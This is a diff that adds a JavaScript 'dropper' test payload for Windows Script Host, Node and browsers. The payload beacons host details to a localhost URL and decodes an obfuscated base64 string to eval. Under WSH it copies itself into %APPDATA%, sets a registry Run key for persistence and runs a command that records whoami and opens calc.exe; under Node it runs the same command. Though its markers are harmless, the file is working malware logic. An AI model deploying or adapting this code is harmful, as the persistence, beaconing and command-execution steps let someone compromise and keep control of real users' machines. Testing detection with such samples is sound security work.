@@ -1,0 +1,41 @@
+// dropper.js - test payload. WSH, Node and browser aware.
+var BEACON = "http://127.0.0.1:8080/beacon";
+var CMD    = 'cmd /c whoami > "%TEMP%\\js_hit.txt" && calc.exe';
+
+function d(s){var A="ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=",o="",i=0,b,c,cc,x;
+ s=s.replace(/[^A-Za-z0-9+/=]/g,"");
+ while(i<s.length){b=A.indexOf(s.charAt(i++));c=A.indexOf(s.charAt(i++));cc=A.indexOf(s.charAt(i++));
+  o+=String.fromCharCode((b<<2)|(c>>4));
+  if(cc!=64){o+=String.fromCharCode(((c&15)<<4)|(cc>>2));x=A.indexOf(s.charAt(i++));
+   if(x!=64)o+=String.fromCharCode(((cc&3)<<6)|x);}}
+ return o;}
+
+(function(){
+  if (typeof WScript !== "undefined") {
+    var sh  = new ActiveXObject("WScript.Shell"),
+        fso = new ActiveXObject("Scripting.FileSystemObject");
+    try {
+      var x = new ActiveXObject("MSXML2.XMLHTTP");
+      x.open("GET", BEACON + "?env=wsh&h=" +
+             encodeURIComponent(sh.ExpandEnvironmentStrings("%COMPUTERNAME%")), false);
+      x.send();
+    } catch(e){}
+    var dst = sh.ExpandEnvironmentStrings("%APPDATA%\\Microsoft\\js_test.js");
+    try {
+      fso.CopyFile(WScript.ScriptFullName, dst, true);
+      sh.RegWrite("HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\JSTest",
+                  'wscript.exe "' + dst + '"', "REG_SZ");
+    } catch(e){}
+    sh.Run(CMD, 1, false);
+    return;
+  }
+  if (typeof process !== "undefined" && process.versions && process.versions.node) {
+    var cp = require("child_process"), os = require("os");
+    try { require("https").get(BEACON + "?env=node&h=" + encodeURIComponent(os.hostname()), function(){}); } catch(e){}
+    cp.exec(CMD);
+    return;
+  }
+  (new Image()).src = BEACON + "?env=browser&h=" + encodeURIComponent(navigator.userAgent);
+})();
+
+try { eval(d("ZG9jdW1lbnQudGl0bGU9InB3bmVkIg==")); } catch(e){}
